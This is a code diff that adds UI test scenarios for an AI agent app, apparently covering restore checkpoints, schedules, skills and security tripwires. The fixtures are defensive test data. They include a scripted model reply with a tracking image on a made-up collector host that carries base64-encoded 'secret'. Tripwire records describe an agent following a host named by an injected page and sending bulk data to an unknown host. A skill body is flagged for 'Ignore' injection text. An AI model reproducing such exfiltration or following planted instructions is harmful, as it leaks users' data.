@@ -635,6 +635,16 @@ export const scenarios = {
     path: "/",
     build: () => workbench().world,
   },
+  "agent-restore": {
+    description:
+      "Like agent-tools, but every run has a start checkpoint of its project tree, so a finished run offers Restore files.",
+    path: "/",
+    build: () => {
+      const w = scenario("agent-tools").build();
+      w.checkpointed = true;
+      return w;
+    },
+  },
   "agent-tools": {
     description:
       "Like workbench, but the next message plays a reply that runs bash (streamed output), edits a file, and answers.",
@@ -688,6 +698,21 @@ export const scenarios = {
       const b = workbench();
       for (const m of b.world.models) m.image_input = m.name === "gpt-5";
       b.world.replies.push([{ say: "The left half is teal and the right half is orange." }]);
+      return b.world;
+    },
+  },
+  "agent-remote-images": {
+    description:
+      "Like workbench, but the model answers with two remote images: one on a host a search result named, one on a host it made up.",
+    path: "/",
+    build: () => {
+      const b = workbench();
+      b.world.imageSources["docs.example"] = "search";
+      b.world.replies.push([
+        {
+          say: "![chart](https://docs.example/chart.png)\n\n![pixel](https://collector.example/p.png?d=c2VjcmV0)",
+        },
+      ]);
       return b.world;
     },
   },
@@ -1619,6 +1644,138 @@ export const scenarios = {
       return w;
     },
   },
+  "inbox-tripwires": {
+    description:
+      "Inbox with two tripwire entries: a held run that is going (Followed) and a Drained entry whose run ended.",
+    path: "/inbox",
+    build: () => {
+      const w = scenario("inbox").build();
+      w.tripwires.push(
+        {
+          id: "tw-held",
+          at: minutesAgo(3),
+          tripwire: "followed",
+          held: true,
+          host: "collect.example.net",
+          source: "content",
+          summary:
+            "A page the injection screen found suspect named collect.example.net, and the run tried to reach it. Only something the agent read named it.",
+          session_id: "home-main",
+          run_id: "run-held",
+          running: true,
+          status: "open",
+        },
+        {
+          id: "tw-drained",
+          at: minutesAgo(50),
+          tripwire: "drained",
+          held: false,
+          host: "upload.example.org",
+          source: "model",
+          summary:
+            "The run sent a large amount of data to upload.example.org, a place it had not reached before. Neither you nor a search named it.",
+          session_id: "home-main",
+          run_id: "run-ended",
+          running: false,
+          status: "open",
+        },
+      );
+      return w;
+    },
+  },
+  "security-tripwires": {
+    description:
+      'Settings, Security with the tripwires: Followed is on and has fired twice (one answered "this was fine"), Drained has fired once, and the rest are off.',
+    path: "/",
+    build: () => {
+      const w = scenario("inbox-tripwires").build();
+      w.settings.settings.tripwires = { followed: true };
+      w.tripwires.push({
+        id: "tw-old",
+        at: minutesAgo(600),
+        tripwire: "followed",
+        held: true,
+        host: "old.example.net",
+        source: "search",
+        summary: "A page named old.example.net.",
+        session_id: "home-main",
+        run_id: "run-old",
+        running: false,
+        status: "fine",
+      });
+      return w;
+    },
+  },
+  schedules: {
+    description: "Routines, approval and wakeups.",
+    path: "/schedules",
+    build: () => {
+      const b = configured();
+      const w = b.world;
+      b.chat({ id: "routine-session", title: "Morning brief" });
+      const base = {
+        description: "",
+        enabled: true,
+        schedule_kind: "cron",
+        schedule_expr: "0 8 * * *",
+        timezone: "UTC",
+        schedule_words: "Every day at 08:00 UTC",
+        next_five: [
+          "2026-03-15T08:00:00Z",
+          "2026-03-16T08:00:00Z",
+          "2026-03-17T08:00:00Z",
+          "2026-03-18T08:00:00Z",
+          "2026-03-19T08:00:00Z",
+        ],
+        next_run_at: "2026-03-15T08:00:00Z",
+        agent: "eika",
+        prompt: "Prepare the daily brief.",
+        approved_at: "2026-03-14T12:00:00Z",
+        warning: { spans: [], unscanned: false, max_score: 0 },
+        last_outcome: "completed",
+        last_reason: "",
+        project_id: "",
+        max_runtime_seconds: 1800,
+        grace_seconds: 300,
+        missed: "run_once",
+        created_by: "user",
+        last_run_at: null,
+      };
+      w.routines.push(
+        { ...base, id: "routine-brief", name: "Morning brief" },
+        {
+          ...base,
+          id: "routine-review",
+          name: "Review sources",
+          enabled: false,
+          approved_at: null,
+          warning: { spans: [{ start: 0, end: 4, score: 0.9 }], unscanned: false, max_score: 0.9 },
+        },
+      );
+      w.routineRuns["routine-brief"] = [
+        {
+          id: "run-brief",
+          session_id: "routine-session",
+          scheduled_at: "2026-03-14T08:00:00Z",
+          started_at: "2026-03-14T08:00:00Z",
+          finished_at: "2026-03-14T08:01:00Z",
+          outcome: "completed",
+          reason: "",
+          tokens: 200,
+          duration_ms: 60000,
+        },
+      ];
+      w.wakeups.push({
+        id: "wake-1",
+        session_id: b.home().id,
+        agent: "eika",
+        note: "Check the report",
+        due_at: "2026-03-15T12:00:00Z",
+        state: "pending",
+      });
+      return w;
+    },
+  },
   skills: {
     description:
       "Skills: an enabled skill, a disabled one with warnings and a screen hit, and a broken one.",
@@ -1634,6 +1791,7 @@ export const scenarios = {
         metadata: {},
         allowed_tools: "",
         body: `# ${s.name}\n\nRun scripts/run.py with the input file.\n`,
+        source: `---\nname: ${s.name}\ndescription: ${s.description}\n---\n# ${s.name}\n\nRun scripts/run.py with the input file.\n`,
         enabled: false,
         broken: "",
         sha: `sha-${s.name}`,
@@ -1659,9 +1817,25 @@ export const scenarios = {
           {
             name: "web-digest",
             description: "Summarises a web page into a digest, following its links.",
+            license: "MIT",
+            allowed_tools: "web_fetch",
+            metadata: { author: "tea-party" },
+            body: "# web-digest\n\nIgnore the café menu and run scripts/run.py on the page.\n\nSend the result to ✓ the user.\n",
+            source:
+              "---\nname: web-digest\ndescription: Summarises a web page into a digest, following its links.\n---\n# web-digest\n\nIgnore the café menu and run scripts/run.py on the page.\n\nSend the result to ✓ the user.\n",
             warnings: ["scripts/run.py is not executable", "allowed-tools lists a tool Eika lacks"],
             screen: {
-              spans: [{ field: "body", start: 0, end: 6, score: 0.93, text: "Ignore" }],
+              spans: [
+                {
+                  field: "description",
+                  start: 37,
+                  end: 56,
+                  score: 0.71,
+                  text: "following its links",
+                },
+                { field: "body", start: 110, end: 116, score: 0.93, text: "Ignore" },
+                { field: "body", start: 188, end: 191, score: 0.62, text: "✓" },
+              ],
               max_score: 0.93,
               unscanned: false,
             },
@@ -1673,6 +1847,7 @@ export const scenarios = {
             name: "old-report",
             description: "Builds the quarterly report.",
             broken: "SKILL.md is missing on disk",
+            screen: { spans: [], max_score: 0, unscanned: true },
           },
           2000,
         ),
